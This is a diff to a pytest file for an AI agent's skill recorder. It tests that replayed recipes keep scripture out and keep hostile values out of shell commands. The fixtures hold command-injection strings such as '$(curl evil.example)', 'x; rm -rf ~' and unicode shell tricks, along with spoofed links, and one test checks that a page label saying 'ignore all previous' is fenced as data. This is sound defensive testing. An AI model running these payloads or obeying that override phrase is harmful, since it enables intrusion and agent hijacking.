@@ -7,6 +7,7 @@ failure (docs/skill-recorder.md)."""
 
 import asyncio
 import json
+import re
 import secrets
 import sqlite3
 import uuid
@@ -557,6 +558,35 @@ HADITH = (
     'Sahih al-Bukhari 1: "Actions are judged by their intentions, and every person '
     'will get what he intended"'
 )
+EASE = {
+    (94, 5): (
+        "فَإِنَّ مَعَ ٱلْعُسْرِ يُسْرًا",
+        "Fa inna ma'al 'usri yusra",
+        "For indeed, with hardship will be ease.",
+        "پس یقیناً مشکل کے ساتھ آسانی ہے",
+        "अतः निश्चय ही कठिनाई के साथ आसानी है",
+    ),
+    (94, 6): (
+        AYAH,
+        "Inna ma'al 'usri yusra",
+        "Indeed, with hardship will be ease.",
+        "بیشک مشکل کے ساتھ آسانی ہے",
+        "निस्संदेह कठिनाई के साथ आसानी है",
+    ),
+}
+
+
+@pytest.fixture
+def quran_source(monkeypatch):
+    """The Quran's text Iqtibas reads (Fihris's editions: here 94:5-6 beside a few
+    others), offline, so the detector's positive path runs as it does on a server."""
+    from tadbir import fihris, iqtibas
+    from tests.test_fihris import editions
+
+    rows = editions()
+    for index, view in enumerate(fihris.EDITIONS):
+        rows[view] = [*rows[view], *((s, a, texts[index]) for (s, a), texts in EASE.items())]
+    monkeypatch.setattr(iqtibas, "_quotes", iqtibas.build(rows))
 
 
 def a_note(content, request="put the note about ease in notes.md"):
@@ -571,7 +601,7 @@ def a_note(content, request="put the note about ease in notes.md"):
 
 
 @pytest.mark.parametrize("quoted", [AYAH, HADITH], ids=["quran", "hadith"])
-def test_scripture_a_model_wrote_is_never_kept_nor_replayed(quoted, principal):
+def test_scripture_a_model_wrote_is_never_kept_nor_replayed(quoted, principal, quran_source):
     draft = a_note(quoted)
     step = draft["steps"][0]
     # A reference to fetch from the source, never the words.
@@ -603,7 +633,7 @@ def test_a_literal_the_person_never_said_was_written_for_that_run():
     assert said["steps"][0]["replayable"] is True
 
 
-def test_a_request_that_quotes_scripture_keeps_no_draft():
+def test_a_request_that_quotes_scripture_keeps_no_draft(quran_source):
     run = record(
         OWNER,
         f"save {AYAH} in notes.md",
@@ -612,9 +642,11 @@ def test_a_request_that_quotes_scripture_keeps_no_draft():
     with pytest.raises(recorder().NotRecordable) as refused:
         recorder().from_run(OWNER, run)
     assert refused.value.code == "scripture"
+    # The refusal names what the source matched.
+    assert "the Quran, 94:6" in refused.value.message
 
 
-def test_prose_or_an_edit_holding_scripture_is_not_kept():
+def test_prose_or_an_edit_holding_scripture_is_not_kept(quran_source):
     draft = recorder().from_run(OWNER, record(OWNER, WEEKLY, WEEKLY_STEPS))
 
     async def ask(system, text, tokens, task):
@@ -628,6 +660,33 @@ def test_prose_or_an_edit_holding_scripture_is_not_kept():
         with pytest.raises(drafts().DraftError) as refused:
             drafts().update(OWNER, made["id"], {field: AYAH})
         assert refused.value.code == "scripture"
+        assert "the Quran, 94:6" in refused.value.message
+    (parameter, *_rest) = draft["parameters"]
+    with pytest.raises(drafts().DraftError) as refused:
+        drafts().update(
+            OWNER, made["id"], {"parameters": [{"name": parameter["name"], "label": AYAH}]}
+        )
+    assert refused.value.code == "scripture"
+    # Everyday Arabic words the check read are the person's to use.
+    kept = drafts().update(OWNER, made["id"], {"description": EVERYDAY_ARABIC[0]})
+    assert kept["description"] == EVERYDAY_ARABIC[0]
+
+
+def test_an_arabic_edit_the_quran_check_could_not_read_is_not_kept():
+    draft = recorder().from_run(OWNER, record(OWNER, WEEKLY, WEEKLY_STEPS))
+    made = drafts().create(OWNER, draft)
+    (parameter, *_rest) = draft["parameters"]
+    edits = [
+        {"description": EVERYDAY_ARABIC[0]},
+        {"when_to_use": EVERYDAY_ARABIC[1]},
+        {"parameters": [{"name": parameter["name"], "label": EVERYDAY_ARABIC[2]}]},
+    ]
+    for edit in edits:
+        with pytest.raises(drafts().DraftError) as refused:
+            drafts().update(OWNER, made["id"], edit)
+        assert refused.value.code == "unchecked"
+        assert "could not check" in refused.value.message
+        assert "Quran or hadith text" not in refused.value.message
 
 
 GREP = "count the rows for Lahore in data.csv"
@@ -709,10 +768,12 @@ def test_a_value_is_checked_by_its_kind():
 
 def test_a_value_put_into_a_command_line_is_quoted():
     arguments = grep_recipe()["steps"][0]["arguments"]
-    filled = recorder().fill(
-        arguments, {"name": "$(curl evil.example)", "file": "data.csv"}, [], tool="bash"
-    )
-    assert filled == {"command": "grep -c '$(curl evil.example)' data.csv"}
+    # A shell character keeps the value out of the command line altogether (stricter
+    # than quoting it, which a quote the command already had could undo).
+    with pytest.raises(recorder().Unfillable):
+        recorder().fill(
+            arguments, {"name": "$(curl evil.example)", "file": "data.csv"}, [], tool="bash"
+        )
     spaced = recorder().fill(arguments, {"name": "New York", "file": "data.csv"}, [], tool="bash")
     assert spaced == {"command": "grep -c 'New York' data.csv"}
     # Not a command line: the value goes in as it is.
@@ -771,3 +832,307 @@ def test_click_labels_from_a_page_are_fenced_as_data():
     assert "ignore all previous" not in body.lower()
     # The injected label is never clicked by a replay.
     assert draft["steps"][0]["replayable"] is False
+
+
+# ── re-review: values in command lines, links, and text MIZAN cannot check ──
+
+ECHO = 'echo "hello world" into log.txt'
+HOSTILE = ["hello world $(id -un)", "hello world `id -un`"]
+
+
+def echo_recipe(command='echo "hello world" >> log.txt', request=ECHO):
+    built = recorder().build(
+        request, [{"tool": "bash", "input": {"command": command}, "result": {"ok": True}}]
+    )
+    return {"name": "echo-log", "request": request, **built}
+
+
+def bash_writes(command, folder):
+    """What the command line leaves in log.txt when bash runs it."""
+    import subprocess
+
+    (folder / "log.txt").unlink(missing_ok=True)
+    subprocess.run(["bash", "-c", command], cwd=folder, check=True, timeout=10)
+    return (folder / "log.txt").read_text(encoding="utf-8")
+
+
+@pytest.mark.parametrize("value", HOSTILE, ids=["substitution", "backticks"])
+def test_probe_6_a_value_inside_the_commands_own_quotes_is_not_bound(value):
+    recipe = echo_recipe()
+    command = recipe["steps"][0]["arguments"]["command"]
+    assert command["parts"][0] == 'echo "' and recipe["steps"][0]["replayable"]
+    bound = recorder().bind(recipe, f'echo "{value}" into log.txt')
+    assert bound is not None and not bound["complete"]
+    assert "text" in bound["unfit"] and "text" not in bound["values"]
+    with pytest.raises(recorder().Unfillable):
+        recorder().fill(
+            recipe["steps"][0]["arguments"], {"text": value, "file": "log.txt"}, [], "bash"
+        )
+
+
+def test_probe_6_is_handed_to_the_loop_and_an_honest_value_replays(principal):
+    run = record(OWNER, ECHO, [("bash", {"command": 'echo "hello world" >> log.txt'}, {})])
+    store = drafts()
+    made = store.create(OWNER, recorder().from_run(OWNER, run))
+    store.save(OWNER, store.update(OWNER, made["id"], {"name": "echo-log"})["id"])
+    agent = Agent()
+    with approvals.bind_approvals(approvals.ApprovalContext(OWNER, "chat-2", "auto")):
+        assert replay(agent, f'echo "{HOSTILE[0]}" into log.txt') is None
+        assert agent.calls == []
+        assert "cannot go into the recorded steps" in agent._faculty_guidance
+        assert replay(agent, 'echo "good morning" into log.txt') is not None
+    assert agent.calls == [("bash", {"command": 'echo "good morning" >> log.txt'})]
+
+
+def test_an_honest_value_with_spaces_and_arabic_replays_inside_the_quotes(tmp_path):
+    recipe = echo_recipe()
+    for value in ("good morning", "صباح الخير يا احمد"):
+        bound = recorder().bind(recipe, f'echo "{value}" into log.txt')
+        assert bound["complete"] and bound["values"]["text"] == value
+        filled = recorder().fill(recipe["steps"][0]["arguments"], bound["values"], [], "bash")
+        # Put in as it is: the command's own quotes hold it (no quote marks added).
+        assert filled == {"command": f'echo "{value}" >> log.txt'}
+        assert bash_writes(filled["command"], tmp_path) == value + "\n"
+
+
+@pytest.mark.parametrize("value", HOSTILE, ids=["substitution", "backticks"])
+def test_the_same_value_unquoted_in_single_quotes_or_in_a_heredoc_is_refused(value, tmp_path):
+    task = f'echo "{value}" into log.txt'
+    for command in ("echo hello world >> log.txt", "echo 'hello world' >> log.txt"):
+        recipe = echo_recipe(command)
+        arguments = recipe["steps"][0]["arguments"]
+        assert recipe["steps"][0]["replayable"]
+        bound = recorder().bind(recipe, task)
+        assert not bound["complete"] and "text" in bound["unfit"]
+        with pytest.raises(recorder().Unfillable):
+            recorder().fill(arguments, {"text": value, "file": "log.txt"}, [], "bash")
+        # An honest value: one quoted word where the command had none, as it is inside
+        # the command's own single quotes.
+        honest = "صباح الخير"
+        filled = recorder().fill(arguments, {"text": honest, "file": "log.txt"}, [], "bash")
+        assert filled["command"] == f"echo '{honest}' >> log.txt"
+        assert bash_writes(filled["command"], tmp_path) == honest + "\n"
+    # A heredoc as a run wrote it is text written for that run: never replayed.
+    heredoc = echo_recipe("cat >> log.txt <<EOF\nhello world\nEOF")
+    assert heredoc["steps"][0]["replayable"] is False
+    assert not recorder().bind(heredoc, task)["complete"]
+    # Nor is any value put into one, however the recipe was made.
+    made = {
+        "command": {
+            "$": "text",
+            "parts": ["cat >> log.txt <<EOF\n", {"$": "param", "name": "text"}, "\nEOF"],
+        }
+    }
+    for given in (value, "hello world", "EOF"):
+        with pytest.raises(recorder().Unfillable):
+            recorder().fill(made, {"text": given}, [], "bash")
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "a;b",
+        "a|b",
+        "a&b",
+        "a>b",
+        "a<b",
+        "(a)",
+        "{a,b}",
+        "a[b]",
+        "a*",
+        "a?",
+        "!a",
+        "~/x",
+        "#x",
+        "a\\b",
+        "'a'",
+        '"a"',
+        "a\nb",
+        "a\tb",
+        "a‮b",  # right-to-left override
+        "a b",  # line separator
+        "a​b",  # zero width space
+        "＄(id)",  # full-width dollar sign
+        "‘a’",  # typographic quotes
+        "-rf",
+        "－rf",  # full-width hyphen-minus: an option once normalised
+    ],
+)
+def test_a_shell_character_in_any_unicode_form_keeps_a_value_out(value):
+    assert not recorder().inert(value)
+
+
+def test_words_spaces_and_arabic_letters_may_go_into_a_command():
+    for value in ("good morning", "صباح الخير", "São Paulo", "data-2026.csv", "50%", "a,b"):
+        assert recorder().inert(value)
+
+
+def test_a_whole_value_in_a_command_line_stays_one_word():
+    # "run make" records the command as the person's word: another word replays, but a
+    # value of several words is one word too (it never becomes a program and options).
+    whole = {"command": {"$": "param", "name": "command"}}
+    assert recorder().fill(whole, {"command": "make"}, [], "bash") == {"command": "make"}
+    spread = recorder().fill(whole, {"command": "rm -r build"}, [], "bash")
+    assert spread == {"command": "'rm -r build'"}
+    # The fields a tool puts into its command line are quoted; the others are not.
+    tests = {"path": {"$": "param", "name": "folder"}, "framework": "pytest"}
+    filled = recorder().fill(tests, {"folder": "my app"}, [], "run_tests")
+    assert filled == {"path": "'my app'", "framework": "pytest"}
+    program = {"command": "python report.py", "path": {"$": "param", "name": "file"}}
+    filled = recorder().fill(program, {"file": "my notes.txt"}, [], "workspace_run")
+    assert filled == {"command": "python report.py", "path": "my notes.txt"}
+    from security import shell
+
+    assert set(recorder()._COMPOSED) == set(shell.COMMAND_LINES)
+
+
+def test_a_result_with_a_shell_character_is_not_put_into_a_command():
+    arguments = {"command": {"$": "text", "parts": ["cat ", {"$": "result", "step": 1}]}}
+    arguments["command"]["parts"][1]["path"] = ["path"]
+    with pytest.raises(recorder().Unfillable):
+        recorder().fill(arguments, {}, [{"path": "x; rm -rf ~"}], "bash")
+    whole = {"command": {"$": "result", "step": 1, "path": ["path"]}}
+    with pytest.raises(recorder().Unfillable):
+        recorder().fill(whole, {}, [{"path": "$(id)"}], "bash")
+    assert recorder().fill(arguments, {}, [{"path": "notes.md"}], "bash") == {
+        "command": "cat notes.md"
+    }
+
+
+def test_a_language_that_is_not_plain_text_counts_as_a_command_line():
+    # An older recipe that made the language an input still reads as a shell step.
+    arguments = {
+        "language": {"$": "param", "name": "lang"},
+        "command": {"$": "text", "parts": ["echo ", {"$": "param", "name": "text"}]},
+    }
+    with pytest.raises(recorder().Unfillable):
+        recorder().fill(arguments, {"lang": "shell", "text": "$(id)"}, [], "workspace_run")
+    draft = recorder().build(
+        "run it in shell",
+        [{"tool": "workspace_run", "input": {"language": "shell", "command": "ls"}}],
+    )
+    assert draft["steps"][0]["arguments"]["language"] == "shell"  # never an input
+
+
+def test_probe_5_a_link_keeps_the_recorded_host_and_port_and_names_no_one():
+    parameter = {"name": "link", "kind": "link", "example": "https://example.org/a"}
+    userinfo = "https://" + ":".join(["user", secrets.token_hex(4)]) + "@example.org/a"
+    for link in (
+        userinfo,
+        "https://evil.test@example.org/a",
+        "https://example.org:8443/a",
+        "http://example.org/a",
+        "https://example.org.evil.test/a",
+    ):
+        assert not recorder().fits(parameter, link), link
+    for link in ("https://example.org/b?x=1", "https://EXAMPLE.org:443/c"):
+        assert recorder().fits(parameter, link), link
+
+
+EVERYDAY_ARABIC = [
+    "ارسل التقرير الاسبوعي الى احمد غدا",
+    "اكتب ملخص الاجتماع في ملف جديد",
+    "ابحث عن سعر الذهب اليوم في دبي",
+]
+ARABIC_LETTER = re.compile("[؀-ۿݐ-ݿࢠ-ࣿﭐ-﷿ﹰ-﻿]")
+
+
+@pytest.mark.parametrize("request_text", EVERYDAY_ARABIC)
+def test_an_everyday_arabic_request_saves_a_draft(request_text):
+    steps = [
+        ("web_search", {"query": request_text}, {"results": []}),
+        ("workspace_write", {"path": "notes.md", "content": request_text}, {"ok": True}),
+    ]
+    draft = recorder().from_run(OWNER, record(OWNER, request_text, steps))
+    # Nothing is claimed about scripture, and no Arabic text MIZAN could not check is
+    # kept as a literal: the person's own words are an input given each time.
+    assert recorder().scripture(request_text) is None
+    for step in draft["steps"]:
+        assert not ARABIC_LETTER.search(json.dumps(step["arguments"], ensure_ascii=False))
+    (parameter,) = draft["parameters"]
+    assert parameter["example"] == request_text
+    assert draft["notes"] == [recorder().UNCHECKED_INPUT]
+    # The skill's own text holds none of them either (its prose, its example).
+    description, body = recorder().render(draft)
+    assert not ARABIC_LETTER.search(description + body + draft["name"] + draft["when_to_use"])
+    assert "could not check" in body
+    saved = drafts().save(OWNER, drafts().create(OWNER, draft)["id"])
+    assert saved is not None and saved["name"]
+    # "Keep it instead" would put the unchecked words back as a literal.
+    made = drafts().create(OWNER, draft)
+    with pytest.raises(drafts().DraftError) as refused:
+        drafts().update(
+            OWNER, made["id"], {"parameters": [{"name": parameter["name"], "remove": True}]}
+        )
+    assert refused.value.code == "unchecked"
+
+
+@pytest.mark.parametrize("request_text", EVERYDAY_ARABIC)
+def test_with_the_quran_text_read_an_everyday_arabic_request_keeps_its_words(
+    request_text, quran_source
+):
+    steps = [("web_search", {"query": request_text}, {"results": []})]
+    draft = recorder().from_run(OWNER, record(OWNER, request_text, steps))
+    assert draft["steps"][0]["arguments"] == {"query": request_text}
+    assert draft.get("notes", []) == []
+
+
+def test_an_ayah_the_quran_check_could_not_read_is_written_afresh_and_said_so(principal):
+    # Without the Quran's text on the server nothing is claimed, and nothing is kept.
+    assert recorder().scripture(AYAH) is None and recorder().unchecked(AYAH)
+    draft = a_note(AYAH)
+    step = draft["steps"][0]
+    assert step["arguments"]["content"] == {"$": "written", "chars": len(AYAH), "unchecked": True}
+    assert step["replayable"] is False
+    assert draft["notes"] == [recorder().UNCHECKED]
+    assert recorder().UNCHECKED == (
+        "MIZAN could not check this text against the Quran, so it is written afresh each time."
+    )
+    description, body = recorder().render(draft)
+    for text in (json.dumps(draft, ensure_ascii=False), description, body):
+        assert "ٱلْعُسْرِ" not in text
+    assert "could not check" in body and "Quran or hadith text" not in body
+    # The run goes the normal way, where Sidq checks quotes.
+    saved = drafts().save(OWNER, drafts().create(OWNER, draft)["id"])
+    assert saved is not None
+    agent = Agent()
+    with approvals.bind_approvals(approvals.ApprovalContext(OWNER, "chat-2", "auto")):
+        assert replay(agent, "put the note about ease in notes.md") is None
+    assert agent.calls == []
+
+
+def test_the_detector_names_what_the_source_holds(quran_source):
+    assert recorder().scripture(AYAH) == "the Quran, 94:6"
+    assert not recorder().unchecked(AYAH)
+    assert "Sahih al-Bukhari" in recorder().scripture(HADITH)
+    for text in EVERYDAY_ARABIC + ["Make the weekly report for March"]:
+        assert recorder().scripture(text) is None and not recorder().unchecked(text)
+
+
+def test_an_ayah_in_lughahs_seed_sample_is_matched_without_the_editions():
+    # The Uthmani ayahs Lughah's seeds carry are the source's own words.
+    assert recorder().scripture("ٱللَّهُ يَسْتَهْزِئُ بِهِمْ وَيَمُدُّهُمْ") == "the Quran, 2:15"
+
+
+def test_a_page_label_the_quran_check_could_not_read_is_not_replayed():
+    recording = recorder().Recording.model_validate(
+        {
+            "device_id": "device-1",
+            "name": "Send the form",
+            "steps": [
+                {"do": "goto", "url": "https://hr.example.org/form"},
+                {"do": "click", "selector": "#go", "label": "إرسال النموذج"},
+            ],
+        }
+    )
+    draft = recorder().from_recording(recording)
+    clicked = draft["steps"][0]["arguments"]["steps"][1]
+    assert clicked["name"] == {"$": "written", "chars": 13, "unchecked": True}
+    assert draft["steps"][0]["replayable"] is False
+    assert draft["notes"] == [recorder().UNCHECKED]
+    # A recording's Arabic name the check could not read is not taken as its request.
+    named = recorder().from_recording(recording.model_copy(update={"name": EVERYDAY_ARABIC[1]}))
+    assert named["request"] == "Use hr.example.org"
+    assert not ARABIC_LETTER.search(
+        json.dumps(named, ensure_ascii=False).replace("إرسال النموذج", "")
+    )
